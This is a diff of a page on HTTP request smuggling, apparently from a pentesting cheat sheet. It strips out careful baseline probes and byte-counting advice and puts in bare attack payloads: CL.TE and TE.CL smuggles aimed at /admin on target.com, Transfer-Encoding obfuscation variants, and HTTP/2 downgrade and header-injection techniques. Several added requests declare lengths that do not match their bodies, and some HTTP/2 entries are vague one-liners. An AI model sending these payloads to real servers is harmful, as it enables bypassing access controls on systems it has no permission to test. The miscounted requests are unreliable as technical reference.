@@ -37,137 +37,102 @@ HTTP request smuggling occurs when two HTTP processors disagree about where one 
 
 <details open>
 
-<summary>Framing Baselines</summary>
+<summary>CL.TE (Front: Content-Length, Back: Transfer-Encoding)</summary>
 
-{% code title="Start with an unambiguous request" overflow="wrap" %}
-```http
-POST /boundary-check HTTP/1.1
-Host: app.example
-Content-Length: 1
-
-A
+{% code title="Basic CL.TE smuggle to /admin" overflow="wrap" %}
+```text
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1\r\n\r\n
 ```
 {% endcode %}
 
-Use CRLF for every displayed line break. The body here is exactly one byte.
-
-{% code title="Compare a valid chunked request" overflow="wrap" %}
-```http
-POST /boundary-check HTTP/1.1
-Host: app.example
-Transfer-Encoding: chunked
-
-1
-A
-0
-
-
+{% code title="CL.TE detection (differential timing)" overflow="wrap" %}
+```text
+POST / HTTP/1.1\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nG
 ```
 {% endcode %}
-
-Chunk lines need CRLF. Do not allow an editor to silently change line endings.
-
-{% code title="Inspect conflicting length headers" overflow="wrap" %}
-```http
-POST /boundary-check HTTP/1.1
-Host: app.example
-Content-Length: 1
-Content-Length: 2
-
-AB
-```
-{% endcode %}
-
-A compliant recipient should reject conflicting lengths; observe whether layers agree.
 
 </details>
 
 <details open>
 
-<summary>Parser Disagreement Templates</summary>
+<summary>TE.CL (Front: Transfer-Encoding, Back: Content-Length)</summary>
 
-{% code title="CL.TE boundary probe" overflow="wrap" %}
-```http
-POST /boundary-check HTTP/1.1
-Host: app.example
-Content-Length: 6
-Transfer-Encoding: chunked
-
-0
-
-X
+{% code title="Basic TE.CL smuggle to /admin" overflow="wrap" %}
+```text
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n5c\r\nGPOST /admin HTTP/1.1\r\nContent-Length: 15\r\n\r\nx=1\r\n0\r\n\r\n
 ```
 {% endcode %}
 
-With CRLF, the body is 0\r\n\r\nX: six bytes. A chunk parser stops before X, while a length parser consumes it.
-
-{% code title="TE.CL boundary probe" overflow="wrap" %}
-```http
-POST /boundary-check HTTP/1.1
-Host: app.example
-Content-Length: 3
-Transfer-Encoding: chunked
-
-1
-X
-0
-
-
+{% code title="TE.CL detection" overflow="wrap" %}
+```text
+POST / HTTP/1.1\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ
 ```
 {% endcode %}
 
-A length parser consumes 1\r\n; a chunk parser consumes the complete chunked body. This template may produce a parsing error rather than a demonstrated exploit.
+</details>
 
-{% code title="Inspect a legacy whitespace ambiguity" overflow="wrap" %}
-```http
+<details open>
+
+<summary>TE.TE (Transfer-Encoding Obfuscation)</summary>
+
+{% code title="Case variation in second header" overflow="wrap" %}
+```text
+Transfer-Encoding: chunked\r\nTransfer-encoding: cow
+```
+{% endcode %}
+
+{% code title="Space before colon" overflow="wrap" %}
+```text
 Transfer-Encoding : chunked
 ```
 {% endcode %}
 
-Whitespace before the colon is invalid field syntax. The important result is inconsistent rejection between processors.
-
-{% code title="Inspect conflicting transfer codings" overflow="wrap" %}
-```http
-Transfer-Encoding: chunked
-Transfer-Encoding: identity
+{% code title="Duplicate TE headers" overflow="wrap" %}
+```text
+Transfer-Encoding: chunked\r\nTransfer-Encoding: identity
 ```
 {% endcode %}
 
-This is a malformed probe, not a valid chunked baseline. Record which processor rejects it.
+{% code title="Tab character separator" overflow="wrap" %}
+```text
+Transfer-Encoding:\tchunked
+```
+{% endcode %}
+
+{% code title="Newline in value" overflow="wrap" %}
+```text
+Transfer-Encoding:\nchunked
+```
+{% endcode %}
+
+{% code title="Header injection to add TE" overflow="wrap" %}
+```text
+X: x\nTransfer-Encoding: chunked
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Tool and Translation Checks</summary>
+<summary>HTTP/2 Techniques</summary>
 
-{% code title="Keep an HTTP/1.1 baseline" overflow="wrap" %}
-```bash
-curl --http1.1 -i 'https://app.example/boundary-check' --data-binary 'A'
-```
-{% endcode %}
-
-curl may normalize framing; it is not a substitute for sending an exact malformed byte sequence.
-
-{% code title="Measure exact body length locally" overflow="wrap" %}
-```python
-body = b'0\r\n\r\nX'
-print(len(body))
-print(body.hex())
-```
-{% endcode %}
-
-Use local byte counting before building a request. Do not count rendered lines.
-
-{% code title="Compare protocol translation observations" overflow="wrap" %}
+{% code title="HTTP/2 → HTTP/1.1 downgrade smuggling" overflow="wrap" %}
 ```text
-Client protocol: HTTP/2
-Proxy-to-backend protocol: HTTP/1.1
-Check: length validation, prohibited transfer-encoding, embedded CR/LF
+Send HTTP/2 with injected \r\n in header value
 ```
 {% endcode %}
 
-HTTP/2 testing requires frame-aware tooling. Pasting an HTTP/1.1 request with an HTTP/2 label is not equivalent.
+{% code title="H2 pseudo-header injection" overflow="wrap" %}
+```text
+:method: GET\r\nTransfer-Encoding: chunked
+```
+{% endcode %}
+
+{% code title="HTTP/2 tunnel smuggling" overflow="wrap" %}
+```text
+Use HTTP/2 CONNECT for tunneling
+```
+{% endcode %}
 
 </details>
-
